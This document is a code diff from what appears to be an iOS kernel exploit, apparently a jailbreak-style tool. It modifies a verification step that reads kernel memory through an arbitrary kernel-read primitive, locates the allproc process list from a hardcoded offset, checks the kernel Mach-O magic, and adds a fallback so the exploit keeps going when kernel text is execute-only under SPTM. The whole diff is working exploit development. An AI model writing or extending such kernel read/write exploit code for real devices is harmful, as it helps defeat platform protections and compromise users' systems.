@@ -1491,16 +1491,47 @@ static BOOL RCIsCanonicalKernelPointer(uint64_t value) {
         return status;
     }
 
+    // v63 DIAGNOSTIC: raw host_statistics before any retarget — see
+    // whether the freeze is holding or the kernel is overwriting it.
+    {
+        uint32_t diag[4] = {0};
+        mach_msg_type_number_t dc = 4;
+        kern_return_t dkr = host_statistics64(mach_host_self(), 3,
+            (host_info64_t)diag, &dc);
+        [self append:[NSString stringWithFormat:
+            @"DIAG PRE-RETARGET kr=%d count=%u w0=%08x w1=%08x w2=%08x w3=%08x",
+            dkr, dc, diag[0], diag[1], diag[2], diag[3]]];
+    }
+
+    // v63: Try allproc (DATA segment, readable) instead of kernelBase
+    // (TEXT segment, possibly XO under SPTM).
+    uint64_t allproc = info.kernelBase + (0xFFFFFFF00B790280ULL - 0xFFFFFFF00700C000ULL);
+    uint64_t allprocVal = 0;
+    krw_kreadbuf(allproc, &allprocVal, sizeof(allprocVal));
+    [self append:[NSString stringWithFormat:
+        @"DIAG ALLPROC addr=%#llx val=%#llx", allproc, allprocVal]];
+
+    // Also try kernelBase (TEXT segment).
     uint64_t kernelMagic = 0;
     krw_kreadbuf(info.kernelBase, &kernelMagic, sizeof(kernelMagic));
     fprintf(stderr, "INTEGRAL: magic=%08x\n",
         (uint32_t)(kernelMagic & 0xffffffffULL));
     [self append:[NSString stringWithFormat:
-        @"INTEGRAL magic=0x%08x", (uint32_t)(kernelMagic & 0xffffffffULL)]];
-    if ((kernelMagic & 0xffffffffULL) != 0xfeedfacfULL) {
-        [self append:@"INTEGRAL FATAL kernel magic invalid"];
+        @"INTEGRAL magic=0x%08x allproc_valid=%d",
+        (uint32_t)(kernelMagic & 0xffffffffULL),
+        (allprocVal > 0xfffffff000000000ULL && allprocVal < 0xfffffffffffffffeULL) ? 1 : 0]];
+
+    // Accept EITHER: magic matches OR allproc looks like a valid pointer.
+    BOOL magicOk = (kernelMagic & 0xffffffffULL) == 0xfeedfacfULL;
+    BOOL allprocOk = allprocVal > 0xfffffff000000000ULL &&
+                     allprocVal < 0xfffffffffffffffeULL;
+    if (!magicOk && !allprocOk) {
+        [self append:@"INTEGRAL FATAL neither kernel magic nor allproc valid"];
         krw_kread_bulk_session_end();
         return KRWStatusVerificationFailed;
+    }
+    if (!magicOk && allprocOk) {
+        [self append:@"INTEGRAL WARN kernel text XO, but DATA reads work — continuing"];
     }
 
     uint32_t currentUID = (uint32_t)getuid();
